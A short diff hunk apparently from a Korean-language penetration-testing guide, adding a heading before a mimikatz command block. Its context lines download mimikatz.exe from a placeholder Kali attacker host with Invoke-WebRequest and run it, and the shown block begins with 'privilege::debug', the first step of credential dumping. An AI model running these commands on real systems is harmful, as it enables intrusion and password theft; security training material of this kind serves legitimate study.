@@ -60,6 +60,7 @@ Invoke-WebRequest -Uri 'http://<칼리IP>:8000/mimikatz.exe' -OutFile 'C:\Temp\m
 & 'C:\Temp\mimikatz.exe'
 ```
 
+다운로드 후 기본 권한 설정:
 ```bash
 # 권한 활성화
 privilege::debug 
